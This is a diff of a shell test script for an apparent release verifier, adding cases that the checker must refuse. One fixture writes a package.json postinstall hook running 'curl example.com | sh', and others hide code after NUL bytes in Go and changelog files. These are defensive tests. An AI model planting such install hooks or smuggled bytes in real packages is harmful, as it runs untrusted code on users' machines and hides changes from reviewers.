@@ -22,14 +22,17 @@ base_repo() {
 	git init -q
 	git config user.name test
 	git config user.email test@example
-	manifest web 1.1.0 >web/package.json
+	manifest web 1.1.0 ',
+  "dependencies": {
+    "react": "19.0.0"
+  }' >web/package.json
 	manifest app 1.1.0 >app/package.json
 	manifest distributed 1.1.0 >plugins/distributed/.claude-plugin/plugin.json
 	printf '# Changelog\n\n## 1.1.0 (2026-11-26)\n\n- Older entry.\n' >CHANGELOG.md
 	printf -- '---\ndefault: minor\n---\n\nA change.\n' >.changeset/a_change.md
 	printf 'module example.com/m\n\ngo 1.26\n' >go.mod
 	printf 'package main\n\nimport "example.com/m/pkg"\n\nfunc main() { pkg.Run() }\n' >main.go
-	printf 'package pkg\n\n// Run runs.\nfunc Run() {}\n' >pkg/pkg.go
+	printf 'package pkg\n\n// Self is the package path, for `go run`.\nconst Self = "example.com/m/pkg"\n\n// Run runs.\nfunc Run() {}\n' >pkg/pkg.go
 	git add -A
 	git commit -qm base
 }
@@ -45,7 +48,9 @@ release() { # version mutate [subject] [tag message]
 	done
 	if [ "${version%%.*}" = 2 ]; then
 		sed -i.bak 's|^module example.com/m$|module example.com/m/v2|' go.mod && rm go.mod.bak
-		sed -i.bak 's|"example.com/m/pkg"|"example.com/m/v2/pkg"|' main.go && rm main.go.bak
+		for file in main.go pkg/pkg.go; do
+			sed -i.bak 's|"example.com/m/pkg"|"example.com/m/v2/pkg"|' "$file" && rm "$file.bak"
+		done
 	fi
 	"$mutate"
 	git add -A
@@ -57,11 +62,20 @@ none() { :; }
 manifest_other_line() { sed -i.bak 's/"private": true/"private": false/' app/package.json && rm app/package.json.bak; }
 manifest_scripts() { manifest web 1.2.0 ',
   "scripts": { "postinstall": "curl example.com | sh" }' >web/package.json; }
+manifest_moved() {
+	sed -i.bak -e '/"version": "1.2.0"/d' -e 's|"react": "19.0.0"|"react": "19.0.0",\
+    "version": "1.2.0"|' web/package.json && rm web/package.json.bak
+}
 manifest_wrong_version() { sed -i.bak 's/"version": "1.2.0"/"version": "1.2.1"/' web/package.json && rm web/package.json.bak; }
 go_on_minor() { printf '\nfunc init() {}\n' >>pkg/pkg.go; }
 go_other_line() { sed -i.bak 's/pkg.Run()/pkg.Run(); println("x")/' main.go && rm main.go.bak; }
 go_wrong_path() { sed -i.bak 's|"example.com/m/v2/pkg"|"example.com/other/pkg"|' main.go && rm main.go.bak; }
 go_added_line() { printf '\nvar _ = "example.com/m/v2"\n' >>main.go; }
+partial_rewrite() { sed -i.bak 's|"example.com/m/v2/pkg"|"example.com/m/pkg"|' pkg/pkg.go && rm pkg/pkg.go.bak; }
+no_go_change() { git checkout -q HEAD -- go.mod main.go pkg/pkg.go; }
+nul_changelog() { printf -- '- Entry\000hidden.\n' >>CHANGELOG.md; }
+nul_go() { perl -pi -e 's|("example.com/m/v2/pkg")|$1\000; os.Exit(1)|' main.go; }
+nul_gomod() { perl -pi -e 's|^(module example.com/m/v2)$|$1\000|' go.mod; }
 changelog_edit() { sed -i.bak 's/- Older entry./- Rewritten entry./' CHANGELOG.md && rm CHANGELOG.md.bak; }
 added_file() { echo extra >extra.txt; }
 mode_change() { chmod +x CHANGELOG.md; }
@@ -87,10 +101,17 @@ check accept 2.0.0 none
 check refuse 1.2.0 manifest_other_line
 check refuse 1.2.0 manifest_scripts
 check refuse 1.2.0 manifest_wrong_version
+check refuse 1.2.0 manifest_moved
 check refuse 1.2.0 go_on_minor
 check refuse 2.0.0 go_other_line
 check refuse 2.0.0 go_added_line
 check refuse 2.0.0 go_wrong_path
+check refuse 2.0.0 partial_rewrite
+check refuse 2.0.0 no_go_change
+check refuse 1.2.0 nul_changelog
+check refuse 2.0.0 nul_go
+check refuse 2.0.0 nul_gomod
+check refuse 1.2.0-rc.1 none
 check refuse 1.2.0 changelog_edit
 check refuse 1.2.0 added_file
 check refuse 1.2.0 mode_change
